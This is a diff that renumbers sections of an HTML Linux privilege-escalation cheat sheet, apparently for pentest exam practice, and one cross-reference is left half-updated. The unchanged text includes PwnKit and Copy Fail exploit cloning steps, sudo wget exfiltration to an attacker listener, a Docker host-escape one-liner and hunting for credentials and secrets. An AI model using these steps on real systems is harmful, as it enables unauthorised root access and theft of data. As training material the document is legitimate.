@@ -1,26 +1,26 @@
 <span id="ref-c4-i-have-a-linux-shell-what-now"></span>
-<h2 id="ref-12-privilege-escalation-linux-every-vector">12. Privilege Escalation — Linux (every Vector)</h2>
+<h2 id="ref-12-privilege-escalation-linux-every-vector">9. Privilege Escalation — Linux (every Vector)</h2>
 <div class="privescUnifiedIndex">
 <!-- #847: index mirrors privesc-unified.js MAP; update together. -->
-<p><b>Privilege Escalation — One Place: unified index.</b> Linux (12.x) and Windows (13.x) use the same 12 steps in the same order in the unified desk. Pick your step, then your OS. The detailed sections below follow the same vector order. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) and Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) are linked inside each step of the unified desk.</p>
+<p><b>Privilege Escalation — One Place: unified index.</b> Linux (9.x) and Windows (11.x) use the same 12 steps in the same order in the unified desk. Pick your step, then your OS. The detailed sections below follow the same vector order. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) and Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) are linked inside each step of the unified desk.</p>
 <table>
-<tr><th>Step</th><th>Linux (12.x)</th><th>Windows (13.x)</th></tr>
-<tr><td>1. Baseline</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">12.11 Situational awareness — start here →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Windows post-shell workflow →</button></td></tr>
-<tr><td>2. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">12.31 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">13.1 Fast filesystem triage →</button></td></tr>
-<tr><td>3. Automated pass — SAVE + READ</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">12.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">13.2 Automated tools — run these first →</button></td></tr>
-<tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">12.21 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">13.8 DPAPI / credential stores →</button></td></tr>
-<tr><td>5. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">12.13 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">13.6 Token / Potato decision tree →</button></td></tr>
-<tr><td>6. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">12.14 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">13.3 Services — ACL + binary + registry + path →</button></td></tr>
-<tr><td>7. Scheduled execution</td><td><button type="button" onclick="openRef('ref-12-16-cron-timers-scheduled-jobs')">12.16 Cron, timers &amp; scheduled jobs →</button></td><td><button type="button" onclick="openRef('ref-13-3-scheduled-tasks-autoruns')">13.4 Scheduled tasks &amp; autoruns →</button></td></tr>
-<tr><td>8. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">12.22 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">13.13 Named pipes / IPC →</button></td></tr>
-<tr><td>9. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">12.15 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">13.11 Registry / ACL / file permissions →</button></td></tr>
-<tr><td>10. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">12.20 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">12.25 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">12.24 Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">12.27 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Installed / custom applications →</button></td></tr>
-<tr><td>11. Re-enumerate after context change</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">13.15 Windows privesc decision tree →</button></td></tr>
-<tr><td>12. Kernel / driver / CVE LAST</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">12.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">13.14 Kernel / driver CVE triage →</button></td></tr>
+<tr><th>Step</th><th>Linux (9.x)</th><th>Windows (11.x)</th></tr>
+<tr><td>1. Baseline</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">9.11 Situational awareness — start here →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">11.1 Windows post-shell workflow →</button></td></tr>
+<tr><td>2. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">9.31 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">11.1 Fast filesystem triage →</button></td></tr>
+<tr><td>3. Automated pass — SAVE + READ</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">9.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">11.2 Automated tools — run these first →</button></td></tr>
+<tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">9.21 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">11.8 DPAPI / credential stores →</button></td></tr>
+<tr><td>5. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">9.13 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">11.6 Token / Potato decision tree →</button></td></tr>
+<tr><td>6. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">9.14 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">11.3 Services — ACL + binary + registry + path →</button></td></tr>
+<tr><td>7. Scheduled execution</td><td><button type="button" onclick="openRef('ref-12-16-cron-timers-scheduled-jobs')">9.16 Cron, timers &amp; scheduled jobs →</button></td><td><button type="button" onclick="openRef('ref-13-3-scheduled-tasks-autoruns')">11.4 Scheduled tasks &amp; autoruns →</button></td></tr>
+<tr><td>8. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">9.22 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">11.13 Named pipes / IPC →</button></td></tr>
+<tr><td>9. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">9.15 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">11.11 Registry / ACL / file permissions →</button></td></tr>
+<tr><td>10. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">9.20 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">9.25 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">9.24 Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">9.27 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">11.1 Installed / custom applications →</button></td></tr>
+<tr><td>11. Re-enumerate after context change</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">11.15 Windows privesc decision tree →</button></td></tr>
+<tr><td>12. Kernel / driver / CVE LAST</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">9.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">11.14 Kernel / driver CVE triage →</button></td></tr>
 </table>
 </div>
 <details id="ref-12-1-copy-fail-cve-2026-31431">
-<summary>12.1 Copy Fail — CVE-2026-31431</summary>
+<summary>9.1 Copy Fail — CVE-2026-31431</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this only when kernel version evidence matches Copy Fail and local shell is in hand.</p><p><b>If it fails:</b> If it fails, the kernel is patched or not the vulnerable range; return to configuration privesc.</p></div>
 <ul>
 <li>Theori PoC: <a data-pre-exam-only href="https://github.com/theori-io/copy-fail-CVE-2026-31431" target="_blank" rel="noopener noreferrer">https://github.com/theori-io/copy-fail-CVE-2026-31431 ↗</a></li>
@@ -36,12 +36,12 @@ git clone https://github.com/theori-io/copy-fail-CVE-2026-31431
 cd copy-fail-CVE-2026-31431
 ls -la; cat README.md 2&gt;/dev/null | head -n 60
 # Run ONLY the entry point the repo README names for this kernel, in a second
-# shell (see 12.29 recovery plan). Expected success signal: the PoC prints a
+# shell (see 9.29 recovery plan). Expected success signal: the PoC prints a
 # root shell / uid=0(id) — anything else is not a pass. If the README names no
 # entry point that matches this kernel, park the CVE.</code></pre>
 </details>
 <details id="ref-12-2-pkexec-pwnkit-cve-2021-4034">
-<summary>12.2 pkexec / PwnKit — CVE-2021-4034</summary>
+<summary>9.2 pkexec / PwnKit — CVE-2021-4034</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when pkexec is present and the polkit version predates the PwnKit fix.</p><p><b>Needs:</b> local shell and a writable directory to stage in.</p></div>
 <p>Reference: <a data-pre-exam-only href="https://github.com/ly4k/PwnKit" target="_blank" rel="noopener noreferrer">https://github.com/ly4k/PwnKit ↗</a></p>
 <pre class="ref-code"><code class="language-bash">which pkexec
@@ -60,7 +60,7 @@ make 2&gt;/dev/null || gcc -o PwnKit PwnKit.c 2&gt;/dev/null || ls -la
 </details>
 
 <details id="ref-12-2a-v16-high-yield-linux-lpe-pack">
-<summary>12.2A High-Yield Linux LPE Pack — 2023–2025 Before Exotic Kernel Research</summary>
+<summary>9.2A High-Yield Linux LPE Pack — 2023–2025 Before Exotic Kernel Research</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this after configuration checks, when a 2023-2025 local exploit matches exact versions.</p><p><b>If it fails:</b> If it fails, version evidence was wrong; do not cycle exploits blindly, re-check package revisions.</p></div>
 <p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> These are recognition/triage cards. Exact distro package revisions and prerequisites override upstream banners.</p>
 
@@ -135,15 +135,15 @@ systemctl status udisks2 --no-pager 2&gt;/dev/null</code></pre>
 <p><b>regreSSHion (CVE-2024-6387) moved to enumeration §4.2.</b> Remote unauthenticated OpenSSH RCE (race) — not Linux LPE. Full card in <code>02-enumeration.html</code> §4.2 (SSH, port 22); do not burn privesc time on it.</p>
 </details>
 
-<p><strong>Unverified kernel-research cards (12.3–12.9) live at the end of the Linux sections, after 12.28/12.29 — kernel is LAST (see 12.29).</strong> Start at 12.11, not here. The moved cards are: GhostLock (12.3), DirtyFrag (12.4), DirtyClone (12.5), Bad-epoll (12.6), Fragnesia (12.7), OVSwrap (12.8), Pack2TheRoot (12.9) — all UNVERIFIED / triage only.</p>
+<p><strong>Unverified kernel-research cards (9.3–9.9) live at the end of the Linux sections, after 9.28/12.29 — kernel is LAST (see 9.29).</strong> Start at 9.11, not here. The moved cards are: GhostLock (9.3), DirtyFrag (9.4), DirtyClone (9.5), Bad-epoll (9.6), Fragnesia (9.7), OVSwrap (9.8), Pack2TheRoot (9.9) — all UNVERIFIED / triage only.</p>
 <details id="ref-12-10-sudo-wget-privilege-escalation">
-<summary>12.10 sudo wget Privilege Escalation</summary>
+<summary>9.10 sudo wget Privilege Escalation</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when sudo -l shows wget or a similar downloader allowed as root.</p><p><b>Needs:</b> the exact sudo rule and a file or URL root will fetch or overwrite.</p><p><b>Expected output:</b> Look for the downloaded or overwritten file landing with root ownership.</p><p><b>If it fails:</b> If it fails, read the sudo rule literally; argument restrictions usually block the trick.</p></div>
 <p>Reference:
 <a data-pre-exam-only href="https://morgan-bin-bash.gitbook.io/linux-privilege-escalation/sudo-wget-privilege-escalation" target="_blank" rel="noopener noreferrer">https://morgan-bin-bash.gitbook.io/linux-privilege-escalation/sudo-wget-privilege-escalation ↗</a></p>
 <pre class="ref-code"><code class="language-bash">sudo -l
 # Gate: use a wget primitive ONLY if sudo -l shows wget allowed with no
-# argument restriction that blocks it. Define $LHOST first (see 12.12):
+# argument restriction that blocks it. Define $LHOST first (see 9.12):
 # export LHOST=$(ip -4 addr show tun0 2>/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); echo $LHOST
 # Exfiltrate a readable file via POST (only if the allowed wget permits it):
 # Kali listener FIRST — python3 -m http.server does NOT log POST bodies, so use
@@ -165,7 +165,7 @@ chmod +x /tmp/x; /tmp/x   # execution step — without this, /tmp/x is never run
 execution path → check prerequisites → exploit → re-enumerate.</p>
 </blockquote>
 <details id="ref-12-11-linux-privesc-situational-awareness-always-start-here">
-<summary>12.11 Linux PrivEsc Situational Awareness — ALWAYS START HERE</summary>
+<summary>9.11 Linux PrivEsc Situational Awareness — ALWAYS START HERE</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this first on every Linux foothold before choosing a privesc vector.</p><p><b>Needs:</b> local shell, id output, and sudo -l attempted.</p><p><b>Expected output:</b> Look for sudo rights, SUID, capabilities, cron, writable paths, and kernel version in one pass.</p></div>
 <pre class="ref-code"><code class="language-bash">id
 whoami
@@ -212,14 +212,14 @@ env | sort
 systemctl list-units --type=service --state=running
 systemctl list-timers --all
 # No systemd? (container / SysV / OpenRC — every systemctl line above errors.)
-# Fallback baseline instead, then skip to the 12.16 cron checks:
+# Fallback baseline instead, then skip to the 9.16 cron checks:
 ps -ef | head -n 40
 ls /etc/init.d/ 2&gt;/dev/null; ls /etc/rc.d/ 2&gt;/dev/null
 command -v systemctl || echo "no systemctl on this host — use the ps/init.d fallback above"
 </code></pre>
 </details>
 <details id="ref-12-12-automated-enumeration-run-then-manually-validate">
-<summary>12.12 Automated Enumeration — Run, Then Manually Validate</summary>
+<summary>9.12 Automated Enumeration — Run, Then Manually Validate</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this after manual awareness to catch what you missed, not instead of it.</p><p><b>Needs:</b> transfer method for the script and a writable temp directory.</p><p><b>Expected output:</b> Look for highlighted vectors, then prove each manually before exploiting.</p><p><b>If it fails:</b> If it fails to run, check architecture, permissions, and line endings on the transferred file.</p></div>
 <pre class="ref-code"><code class="language-bash"># Define $LHOST once — every download below uses it. tun0 is the usual
 # attack interface; if yours differs, set LHOST to the Kali IP manually.
@@ -274,7 +274,7 @@ chmod +x /tmp/unix-privesc-check
 file owner, ACL, process, version, configuration and execution context. The Linux desk uses the same <code>$LHOST</code> definition and the same <code>-l 2</code> LSE level as this section.</p>
 </details>
 <details id="ref-12-13-sudo-configuration-escapes-cves">
-<summary>12.13 Sudo — Configuration, Escapes &amp; CVEs</summary>
+<summary>9.13 Sudo — Configuration, Escapes &amp; CVEs</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when sudo -l shows any command, version, or environment you might abuse.</p><p><b>Needs:</b> exact sudo version and the full sudo -l output.</p><p><b>If it fails:</b> If it fails, the rule is tighter than it looks; check env_keep and argument limits.</p></div>
 <blockquote>
 <p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE · <code>[REQ:LOCAL_SHELL]</code></p>
@@ -360,7 +360,7 @@ not apply. Harmless test first: <code>sudo -u #-1 id</code>.</li>
 <p>Do not use upstream version strings alone; distro backports matter.</p>
 </details>
 <details id="ref-12-14-suid-sgid-binaries">
-<summary>12.14 SUID / SGID Binaries</summary>
+<summary>9.14 SUID / SGID Binaries</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when find shows SUID/SGID binaries beyond the distro defaults.</p><p><b>Needs:</b> the binary list compared against GTFOBins entries.</p><p><b>If it fails:</b> If it fails, the binary drops privileges or is a default; move to capabilities and cron.</p></div>
 <blockquote>
 <p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE · <code>[REQ:LOCAL_SHELL]</code></p>
@@ -401,7 +401,7 @@ Does it parse attacker-controlled input?
 <p>Reference: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></p>
 </details>
 <details id="ref-12-15-writable-files-directories-ownership">
-<summary>12.15 Writable Files, Directories &amp; Ownership</summary>
+<summary>9.15 Writable Files, Directories &amp; Ownership</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when root-owned scripts, configs, or directories are writable by your user.</p><p><b>Needs:</b> proof of writability and who executes or reads the file.</p><p><b>If it fails:</b> If it fails, check ownership of parent directories; write access alone is not execution.</p></div>
 <p><code>[LINUX:WRITABLE]</code></p>
 <pre class="ref-code"><code class="language-bash"># Scope the expensive pass first (named directories), then the full scan bounded:
@@ -450,7 +450,7 @@ service EnvironmentFile
 </code></pre>
 </details>
 <details id="ref-12-16-cron-timers-scheduled-jobs">
-<summary>12.16 Cron, Timers &amp; Scheduled Jobs</summary>
+<summary>9.16 Cron, Timers &amp; Scheduled Jobs</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when cron jobs or timers run scripts you can influence.</p><p><b>Needs:</b> job schedule, owner, and the script path permissions.</p><p><b>If it fails:</b> If it fails, wait one cycle and check logs; the job may run as your user, not root.</p></div>
 <blockquote>
 <p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE when privileged dependency is writable · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p>
@@ -467,9 +467,9 @@ ls -la /var/spool/cron/crontabs/ 2&gt;/dev/null
 ls -la /var/spool/cron/ 2&gt;/dev/null
 </code></pre>
 <p>Use pspy — observe the trigger cadence before touching anything:</p>
-<pre class="ref-code"><code class="language-bash"># Absolute path — 12.12 downloaded it as /tmp/pspy (not ./pspy64), and the
+<pre class="ref-code"><code class="language-bash"># Absolute path — 9.12 downloaded it as /tmp/pspy (not ./pspy64), and the
 # cwd here may not be /tmp. Check it exists first:
-ls -l /tmp/pspy* 2&gt;/dev/null || echo "pspy not downloaded — do 12.12 first"
+ls -l /tmp/pspy* 2&gt;/dev/null || echo "pspy not downloaded — do 9.12 first"
 /tmp/pspy -pf -i 1000
 </code></pre>
 <p>For a systemd unit, check its trigger in the same place — do not split the check across sections:</p>
@@ -490,10 +490,10 @@ systemctl show &lt;unit-from-list-timers&gt; -p User,ExecStart
 <li>[ ] Symlink/TOCTOU</li>
 <li>[ ] Backup/archive command</li>
 </ul>
-<p>Also check systemd timers in <strong>12.19</strong>.</p>
+<p>Also check systemd timers in <strong>9.19</strong>.</p>
 </details>
 <details id="ref-12-17-path-hijacking">
-<summary>12.17 PATH Hijacking</summary>
+<summary>9.17 PATH Hijacking</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when a privileged script calls commands without absolute paths.</p><p><b>Needs:</b> a writable directory early in the PATH the privileged process uses.</p><p><b>Expected output:</b> Look for your planted binary executing in the privileged context.</p><p><b>If it fails:</b> If it fails, the process likely resets PATH; check sudo secure_path and service environment.</p></div>
 <p><code>[LINUX:PATH]</code></p>
 <p>Find relative execution:</p>
@@ -517,7 +517,7 @@ Can the privileged process be triggered?
 <p>Do not modify PATH blindly; first establish the exact execution context.</p>
 </details>
 <details id="ref-12-18-linux-capabilities">
-<summary>12.18 Linux Capabilities</summary>
+<summary>9.18 Linux Capabilities</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when getcap shows binaries with cap_setuid, cap_dac_override, or similar.</p><p><b>Needs:</b> capability list and a GTFOBins-style abuse for that binary.</p><p><b>Expected output:</b> Look for a root shell or file read through the capability, proven by id.</p><p><b>If it fails:</b> If it fails, the capability may be in the permitted set only; check effective flags.</p></div>
 <blockquote>
 <p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE when capability semantics match · <code>[REQ:LOCAL_SHELL]</code></p>
@@ -548,7 +548,7 @@ exploitation.</p>
 <p>Reference: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></p>
 </details>
 <details id="ref-12-19-systemd-services-timers">
-<summary>12.19 Systemd, Services &amp; Timers</summary>
+<summary>9.19 Systemd, Services &amp; Timers</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when custom services or timers run writable binaries or scripts.</p><p><b>Needs:</b> unit files, ExecStart paths, and their permissions.</p><p><b>Expected output:</b> Look for a service you can modify or restart into your code as root.</p><p><b>If it fails:</b> If it fails, you may lack restart rights; check polkit and timer triggers instead.</p></div>
 <blockquote>
 <p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE when privileged dependency is writable · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p>
@@ -561,7 +561,7 @@ find /etc/systemd /lib/systemd /usr/lib/systemd /run/systemd/system /etc/systemd
 systemctl list-unit-files --state=enabled
 systemctl cat &lt;unit-from-list-timers&gt;  # unit name comes from list-timers — never hard-code cron.service
 systemctl status &lt;unit-from-list-timers&gt;
-# Trigger validation — same commands as in 12.16; keep them together:
+# Trigger validation — same commands as in 9.16; keep them together:
 systemctl show &lt;unit-from-list-timers&gt; -p User,ExecStart
 ls -l /tmp/pspy* 2&gt;/dev/null &amp;&amp; /tmp/pspy -pf -i 1000
 </code></pre>
@@ -580,7 +580,7 @@ ls -l /tmp/pspy* 2&gt;/dev/null &amp;&amp; /tmp/pspy -pf -i 1000
 <p>Writable-unit search (including user units and runtime units) is at the top of this section — <code>find /etc/systemd /lib/systemd /usr/lib/systemd /run/systemd/system /etc/systemd/user ~/.config/systemd/user -writable</code>. User units (<code>/root/.config/systemd/user/</code>, <code>/etc/systemd/user/</code>) and runtime units (<code>/run/systemd/system/</code>) are searched there too; a writable unit in YOUR OWN <code>~/.config/systemd/user/</code> is not a privesc.</p>
 </details>
 <details id="ref-12-20-nfs-rpc-network-filesystems">
-<summary>12.20 NFS / RPC / Network Filesystems</summary>
+<summary>9.20 NFS / RPC / Network Filesystems</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when NFS exports or RPC services are reachable and exports look permissive.</p><p><b>Needs:</b> export list and no_root_squash or writable share evidence.</p></div>
 <p><code>[LINUX:NFS]</code></p>
 <pre class="ref-code"><code class="language-bash"># $TARGET_HOST = the NFS server IP (from the enumeration notes — the host that
@@ -621,7 +621,7 @@ mount | grep /tmp/mnt || echo "unmounted"
 </code></pre>
 </details>
 <details id="ref-12-21-ssh-credentials-secrets">
-<summary>12.21 SSH, Credentials &amp; Secrets</summary>
+<summary>9.21 SSH, Credentials &amp; Secrets</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when home directories, backups, or configs may hold keys and passwords.</p><p><b>Needs:</b> read access to the locations and a list of users to test against.</p><p><b>If it fails:</b> If it fails, keys may be passphrase-protected; crack offline or hunt config passwords.</p></div>
 <p><code>[LINUX:CREDS]</code></p>
 <pre class="ref-code"><code class="language-bash"># Scope to readable paths first at depth 4; /root is unreadable low-priv (its
@@ -661,10 +661,10 @@ shell history
 </code></pre>
 </details>
 <details id="ref-12-22-processes-proc-ipc-secrets-in-memory">
-<summary>12.22 Processes, /proc, IPC &amp; Secrets in Memory</summary>
+<summary>9.22 Processes, /proc, IPC &amp; Secrets in Memory</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when privileged processes run and their command lines or memory may leak secrets.</p><p><b>Needs:</b> process list with owners and readable /proc entries.</p><p><b>If it fails:</b> If it fails, hidepid or ptrace scope is blocking you; pivot to files and configs.</p></div>
 <p><code>[LINUX:PROCESSES]</code></p>
-<pre class="ref-code"><code class="language-bash"># Baseline ps/ss already ran in 12.11 — not repeated here; this section adds
+<pre class="ref-code"><code class="language-bash"># Baseline ps/ss already ran in 9.11 — not repeated here; this section adds
 # only the /proc inspection below.
 # cmdline and environ are NUL-separated: plain `cat` prints one long glued
 # string. Use tr to restore the separators:
@@ -687,7 +687,7 @@ ls -la /proc/&lt;PID&gt;/fd 2&gt;/dev/null
 </ul>
 </details>
 <details id="ref-12-23-d-bus-polkit-packagekit">
-<summary>12.23 D-Bus, Polkit &amp; PackageKit</summary>
+<summary>9.23 D-Bus, Polkit &amp; PackageKit</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when polkit rules or PackageKit look permissive for your user.</p><p><b>Expected output:</b> Look for actions your user can trigger without admin auth, proven by pkcheck or logs.</p><p><b>If it fails:</b> If it fails, the rule requires admin auth; note it and return to sudo/SUID routes.</p></div>
 <p><code>[LINUX:POLKIT]</code></p>
 <pre class="ref-code"><code class="language-bash">busctl --system list 2&gt;/dev/null
@@ -714,7 +714,7 @@ to install packages as root; patched in 1.3.5.</p>
 <p>Reference: <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-41651" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-41651 ↗</a></p>
 </details>
 <details id="ref-12-24-snap-apparmor-security-frameworks">
-<summary>12.24 Snap, AppArmor &amp; Security Frameworks</summary>
+<summary>9.24 Snap, AppArmor &amp; Security Frameworks</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when snap, AppArmor, or similar frameworks are present and possibly misconfigured.</p><p><b>Needs:</b> framework state and any profiles or interfaces granted to your user.</p><p><b>If it fails:</b> If it fails, the profile is enforcing correctly; do not fight it, find another vector.</p></div>
 <p><code>[LINUX:SNAP]</code></p>
 <pre class="ref-code"><code class="language-bash">snap version 2&gt;/dev/null
@@ -738,7 +738,7 @@ sestatus 2&gt;/dev/null
 </ul>
 </details>
 <details id="ref-12-25-containers-docker-lxc-lxd">
-<summary>12.25 Containers, Docker, LXC &amp; LXD</summary>
+<summary>9.25 Containers, Docker, LXC &amp; LXD</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you are in a container or the docker/lxd group or socket is reachable.</p><p><b>Needs:</b> proof of container context, socket access, or group membership.</p><p><b>Expected output:</b> Look for host filesystem access or a privileged container you can start.</p><p><b>If it fails:</b> If it fails, check socket permissions and whether the container is actually privileged.</p></div>
 <blockquote>
 <p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · △ validate actual host-resource control · <code>[REQ:LOCAL_SHELL]</code></p>
@@ -785,7 +785,7 @@ docker run --rm --privileged -v /:/host alpine chroot /host /bin/sh
 </code></pre>
 </details>
 <details id="ref-12-26-wildcards-symlinks-toctou">
-<summary>12.26 Wildcards, Symlinks &amp; TOCTOU</summary>
+<summary>9.26 Wildcards, Symlinks &amp; TOCTOU</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when privileged jobs expand wildcards or follow symlinks in writable directories.</p><p><b>Needs:</b> the job command line and a writable directory it operates in.</p><p><b>Expected output:</b> Look for your crafted filename or symlink being acted on by the privileged job.</p><p><b>If it fails:</b> If it fails, the tool may use -- or absolute paths; read the exact invocation again.</p></div>
 <p><code>[LINUX:TOCTOU]</code></p>
 <h3>Wildcards</h3>
@@ -818,7 +818,7 @@ find /tmp /var/tmp -maxdepth 2 -type l -ls 2&gt;/dev/null | head -n 50
 # TOCTOU / cadence: watch what the privileged job actually runs and when:
 ls -l /tmp/pspy* 2&gt;/dev/null &amp;&amp; /tmp/pspy -pf -i 1000
 # Then match each finding to the privileged command that consumes it (cron in
-# 12.16, systemd in 12.19) before assuming a wildcard/symlink/TOCTOU path.</code></pre>
+# 9.16, systemd in 9.19) before assuming a wildcard/symlink/TOCTOU path.</code></pre>
 <h3>Symlink</h3>
 <pre class="ref-code"><code class="language-text">Privileged process
       ↓
@@ -839,7 +839,7 @@ use()
 a race condition.</p>
 </details>
 <details id="ref-12-27-application-language-plugin-hijacking">
-<summary>12.27 Application / Language / Plugin Hijacking</summary>
+<summary>9.27 Application / Language / Plugin Hijacking</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when privileged apps load plugins, libraries, or modules from writable paths.</p><p><b>Needs:</b> load path evidence and write access to a searched location.</p><p><b>If it fails:</b> If it fails, the app likely uses absolute or signed paths; verify with strace-style evidence.</p></div>
 <p><code>[LINUX:PLUGIN]</code></p>
 <p>Check:</p>
@@ -854,7 +854,7 @@ find / -xdev -writable -type d 2&gt;/dev/null | head -n 100
 </code></pre>
 <p>Look for:</p>
 <pre class="ref-code"><code class="language-text">LD_PRELOAD            # IGNORED for setuid binaries (secure-execution mode) — only useful
-LD_LIBRARY_PATH       # for non-setuid privileged processes, or sudo env_keep cases (see 12.13)
+LD_LIBRARY_PATH       # for non-setuid privileged processes, or sudo env_keep cases (see 9.13)
 RPATH
 RUNPATH
 PYTHONPATH
@@ -865,14 +865,14 @@ Java classpath
 plugin directories
 application-specific module loaders
 </code></pre>
